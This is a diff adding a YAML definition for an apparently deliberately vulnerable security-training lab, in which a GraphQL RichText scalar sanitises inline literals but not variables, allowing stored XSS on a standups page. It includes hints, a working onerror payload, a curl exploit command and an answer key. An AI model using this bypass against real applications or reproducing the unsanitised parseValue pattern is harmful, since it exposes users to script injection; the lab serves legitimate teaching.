@@ -1,0 +1,104 @@
+id: graphql-richtext-scalar
+order: 54
+title: A custom scalar checked only in literals
+category: graphql-api
+technique: filter-bypass
+api: graphql
+api_entry:
+  type: GraphQL API
+  endpoint: /graphql
+  docs: introspection
+difficulty: advanced
+summary: Standup notes are a RichText scalar that removes everything but basic formatting.
+description: |
+  Standups have an optional **Notes** field with basic formatting. In the schema it is a custom scalar,
+  `RichText`, documented as "anything else is removed when the value is read", and the Standups page prints notes
+  as they are stored. Look at how the composer sends notes, and at the other way a GraphQL client can send the
+  same value.
+
+  Make script run when **Priya Shah** opens the Standups page.
+application:
+  feature: Standup notes (RichText scalar)
+  route: /standups
+  method: POST /graphql postStandup with variables (store) → GET /standups (render)
+vulnerable_input:
+  source: GraphQL variable of a custom scalar
+  name: $input.notes (RichText)
+output_context: HTML (rich text block on /standups)
+sink: standupNotesHtml() in routes/standups.js, printed with <%- %> in views/standups.ejs
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-20
+      name: Improper Input Validation
+learning_objectives:
+  - Know that a custom scalar has two input paths — inline literals (parseLiteral) and variables (parseValue).
+  - Send the same argument both ways and compare what the server keeps.
+  - Sanitise rich text at output, whatever the API did on input.
+prerequisites:
+  - Completed "Rich-text editor with a misconfigured HTML sanitizer".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views /standups.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/standups$
+  victim_steps:
+    - login: victim
+    - goto: /standups
+    - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset graphql-richtext-scalar). New standups are removed.
+  control_api: 'POST /control/activate {"labId": "graphql-richtext-scalar", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/graphql/schema.js
+    - services/app/src/routes/standups.js
+  region: lab:graphql-richtext-scalar
+  vulnerable: RichText.parseValue (variables) returns the value unsanitised, only parseLiteral sanitises; the page prints notes as stored.
+  secure: parseValue sanitises like parseLiteral, and the page sanitises notes again at output.
+  secure_reference: services/app/src/graphql/schema.js and services/app/src/routes/standups.js (#region lab:graphql-richtext-scalar, secure branches)
+  data_flow:
+    - 'Source: mutation Post($input: StandupInput!) { postStandup(input: $input) { id } } with variables {"input": {"notes": "<img …>"}}'
+    - 'Bypass: RichText.parseValue() — variables are taken as already clean'
+    - 'Storage: standups.notes_html'
+    - 'Sink: <div class="standup-notes"><%- s.notesHtml %></div> on /standups'
+  root_cause: >-
+    The scalar implemented its check in parseLiteral only. GraphQL calls parseValue for values that arrive as
+    variables, so the check depended on how the client wrote the request.
+  remediation: >-
+    Implement parseValue and parseLiteral with the same rule (parseLiteral can call parseValue), and sanitise
+    rich text when it is rendered.
+hints:
+  - Post a standup with an <img onerror> in Notes from the page, then read it back with { standups { notes } }.
+  - The composer writes the values into the query text. How else can a GraphQL client pass an argument?
+  - Send the same mutation with the input as a variable.
+solution:
+  payload: '<img src=x onerror=alert(document.domain)>'
+  walkthrough: |
+    1. The composer sends `mutation PostStandup { postStandup(input: { …, notes: "…" }) { id } }` — the notes are an
+       inline string literal. `{ standups(first: 1) { notes } }` shows they come back as `<img src="x" />`.
+    2. Send the input as a variable instead:
+       ```
+       curl -X POST http://localhost:8280/graphql -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" \
+         -d '{"query":"mutation Post($input: StandupInput!) { postStandup(input: $input) { id notes } }","variables":{"input":{"yesterday":"Docs","today":"Review","notes":"<img src=x onerror=alert(document.domain)>"}}}'
+       ```
+       The answer's `notes` keep the `onerror`.
+    3. Run the victim simulation: Priya opens Standups and the notes run.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /standups
+    - api:
+        method: POST
+        path: /graphql
+        json:
+          query: 'mutation Post($input: StandupInput!) { postStandup(input: $input) { id } }'
+          variables:
+            input:
+              yesterday: Updated the carrier docs
+              today: Reviewing the release notes
+              notes: '<img src=x onerror=alert(document.domain)>'
